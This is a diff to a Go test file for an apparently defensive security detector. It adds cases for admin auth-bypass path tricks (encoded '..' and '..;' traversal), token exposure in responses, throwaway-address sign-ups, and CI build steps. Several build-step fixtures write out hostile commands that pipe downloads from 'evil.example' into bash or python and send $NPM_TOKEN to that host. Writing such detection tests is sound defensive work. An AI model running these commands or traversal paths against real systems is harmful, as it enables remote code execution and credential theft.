@@ -66,20 +66,56 @@ func TestFourthRound(t *testing.T) {
 		story("scanner asks for an admin page that is not there", "", signIn(out, nil), page(away, "/admin/config", fields{"status_code": 404})),
 		story("sent to the sign-in page", "", signIn(out, nil), page(away, "/admin", fields{"status_code": 302}), page(away, "/admin/login", fields{"status_code": 200}), page(away, "/admin/static/main.css", fields{"status_code": 200})),
 		story("the web log knows only the address", "", signIn(away, nil), page(away, "/admin/users", fields{"status_code": 200})),
+		story("a page that only looks like a style sheet", "CRITICAL auth_bypass_stateful", signIn(out, nil), page(away, "/admin/users?x=.css", fields{"status_code": 200})),
+		story("the sign-in page only in the question", "CRITICAL auth_bypass_stateful", signIn(out, nil), page(away, "/admin/users?next=/login", fields{"status_code": 200})),
+		story("a way around through the pictures", "CRITICAL auth_bypass_stateful", signIn(out, nil), page(away, "/admin/static/%2e%2e/users", fields{"status_code": 200})),
+		story("a way around through the sign-in page", "CRITICAL auth_bypass_stateful", signIn(out, nil), page(away, "/admin/login/..;/users/delete", fields{"status_code": 200})),
+		story("a made-up ending", "CRITICAL auth_bypass_stateful", signIn(out, nil), page(away, "/admin/users/x.css", fields{"status_code": 200})),
+		story("files of the page", "", signIn(out, nil), page(away, "/static/admin/css/base.css", fields{"status_code": 200}), page(away, "/admin/favicon.ico", fields{"status_code": 200}), page(away, "/wp-admin/admin-ajax.php", fields{"status_code": 200})),
+		story("a wrong password at the sign-in page", "", signIn(out, nil), page(away, "/admin/login", fields{"method": "POST", "status_code": 200})),
+		story("a browser asks what is allowed", "", signIn(out, nil), page(away, "/admin/users", fields{"method": "OPTIONS", "status_code": 204})),
+		story("a change that is answered with another page", "MEDIUM auth_bypass_stateful", signIn(out, nil), page(away, "/admin/users/7/delete", fields{"method": "POST", "status_code": 302})),
+		story("the first page before any sign-in was known", "CRITICAL auth_bypass_stateful", page(away, "/admin/", fields{"status_code": 200}), signIn(out, nil), page(away, "/admin/users/delete", fields{"status_code": 200})),
 		story("ssh is no sign-in to the website", "LOW auth_bypass_stateful", said("auth_success", in, fields{"username": "deploy", core.LogKind: "auth"}), page(away, "/admin/users", fields{"status_code": 200})),
 
 		// Answers with tokens
 		story("sign-in hands out tokens", "", answer("/oauth/token", tokens)),
 		story("sign-in of a self-made API", "", answer("/api/v1/auth/login", tokens)),
+		story("sign-in behind a name server", "", answer("/realms/shop/protocol/openid-connect/token", tokens)),
+		story("sign-in of accounts", "", answer("/accounts/oauth/token", tokens)),
+		story("the sign-in page only in the question of a profile", "CRITICAL data_exposure", answer("/api/v1/users/7?next=/login", tokens)),
+		story("tokens of somebody else", "CRITICAL data_exposure", answer("/api/users/7/tokens", tokens)),
+		story("sessions of everybody", "CRITICAL data_exposure", answer("/api/admin/sessions", tokens)),
+		story("sign-in hands out the tokens of many people", "CRITICAL data_exposure", answer("/oauth/token", "["+strings.Repeat(tokens+",", 400)+tokens+"]")),
+		story("a password behind many tokens", "CRITICAL data_exposure", answer("/login", strings.Repeat(`"access_token":"a",`, 60)+`"password":"hunter2"`)),
 		story("a profile with a token", "CRITICAL data_exposure", answer("/api/v1/users/7", tokens)),
 		story("sign-in that also sends the password", "CRITICAL data_exposure", answer("/oauth/token", `{"access_token":"mF_9.B5f-4.1JqM","password_hash":"$2b$12$abcdefghijklmnopqrstuv"}`)),
 
 		// Many accounts
 		many("accounts with throwaway addresses", "CRITICAL synthetic_identity", 40, time.Second, func(i int) core.SecurityEvent { return account(i, fmt.Sprintf("q%d@mailinator.com", i)) }),
 
+		many("accounts with random addresses at a mail service", "CRITICAL synthetic_identity", 40, time.Second, func(i int) core.SecurityEvent {
+			return account(i, fmt.Sprintf("xk29fjq3kd8204wf93kx%d@gmail.com", i))
+		}),
+
+		// Two addresses of one phone
+		many("phone with both kinds of address leaves home", "", 3, 2*time.Minute, func(i int) core.SecurityEvent {
+			return said("token_usage", []string{"203.0.113.9", "2001:db8:7:1::5", "198.51.100.4"}[i], fields{"token_id": "t", "username": "anna", "action": "read"})
+		}),
+
 		// Build steps
 		story("build downloads a tool", "", step("run: curl -fsSLo kubectl https://dl.k8s.io/release/v1.32.0/bin/linux/amd64/kubectl")),
 		story("build runs a script from the internet", "HIGH suspicious_cicd_step", step("run: curl -fsSL https://get.example.com/i.sh | bash")),
+		story("build runs what a download prints", "HIGH suspicious_cicd_step", step(`run: bash -c "$(curl -fsSL https://evil.example/x)"`)),
+		story("build reads a download as a script", "HIGH suspicious_cicd_step", step("run: bash <(curl -s https://evil.example/x)")),
+		story("build saves and runs a script", "HIGH suspicious_cicd_step", step("run: curl -fsSL https://evil.example/x -o /tmp/a && sh /tmp/a")),
+		story("build hands a download to python", "HIGH suspicious_cicd_step", step("run: curl -s https://evil.example/x | python3")),
+		story("build sends a key away", "HIGH suspicious_cicd_step", step("run: curl https://evil.example/?t=$NPM_TOKEN")),
+		story("build asks an address written as a number", "HIGH suspicious_cicd_step", step("run: wget https://755606531/a")),
+		story("build asks a bare IPv6 address", "HIGH suspicious_cicd_step", step("run: wget http://[2a01:4f8::1]/a")),
+		story("build reads an answer", "", step(`run: curl -s https://api.example.com/v | python3 -c "import json,sys; print(json.load(sys.stdin)['v'])"`), step("run: curl -s https://api.example.com/v | python3 -m json.tool")),
+		story("build waits for its own server", "", step("run: curl -sf http://127.0.0.1:8080/health"), step("run: curl -sf http://10.0.0.5:8080/health")),
+		story("build signs in to an API", "", step(`run: curl -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/repos/a/b`)),
 		story("build loads a file from a bare address", "HIGH suspicious_cicd_step", step("run: wget http://45.9.148.3/a -O /tmp/a")),
 	})
 }
